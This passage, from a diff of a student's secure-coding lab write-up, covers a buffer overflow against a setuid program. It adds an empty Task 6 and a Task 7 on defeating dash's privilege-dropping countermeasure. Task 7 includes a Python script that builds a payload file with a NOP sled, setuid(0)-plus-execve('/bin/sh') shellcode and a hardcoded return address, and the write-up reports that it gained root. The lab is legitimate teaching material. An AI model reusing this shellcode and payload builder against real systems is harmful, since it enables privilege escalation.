@@ -155,6 +155,65 @@ sys.stdout.buffer.write(content)
 
 ![image](https://github.com/udayk01/Secure_Coding/assets/52235763/bb867e06-0724-46ca-8c7a-1ba4e4b24da6)
 
+Here I have put the start  value as 100 and return address rbp.
+
+# TASK-6
+
+## Launching Attack on 64-bit Program (Level 4)
+
+
+
+# TASK-7
+
+## Defeating dash’s Countermeasure
+
+The dash shell in the Ubuntu OS drops privileges when it detects that the effective UID does not equal to the real UID.
+
+We link to dash 
+
+$ sudo ln -sf /bin/dash /bin/sh
+
+Only the setuid version was able to get root acess.
+
+Repeating the level 1 steps, using updated shellcode
+
+```
+#!/usr/bin/python3
+import sys
+
+# Replace the content with the actual shellcode
+shellcode= (
+  "\x31\xdb\x31\xc0\xb0\xd5\xcd\x80"
+  "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f"
+  "\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\x31"
+  "\xd2\x31\xc0\xb0\x0b\xcd\x80" 
+).encode('latin-1')
+
+# Fill the content with NOP's
+content = bytearray(0x90 for i in range(517)) 
+
+##################################################################
+# Put the shellcode somewhere in the payload
+start = 400               # Change this number 
+content[start:start + len(shellcode)] = shellcode
+
+# Decide the return address value 
+# and put it somewhere in the payload
+ret    = 0xffffcab8 + 200          # Change this number 
+offset = 112        # Change this number 
+
+L = 4     # Use 4 for 32-bit address and 8 for 64-bit address
+content[offset:offset + L] = (ret).to_bytes(L,byteorder='little') 
+##################################################################
+
+# Write the content to a file
+with open('badfile', 'wb') as f:
+  f.write(content)
+```
+![image](https://github.com/udayk01/Secure_Coding/assets/52235763/9d8eee7e-4a1e-46f9-b771-5576b111b83f)
+
+
+
 
 
 
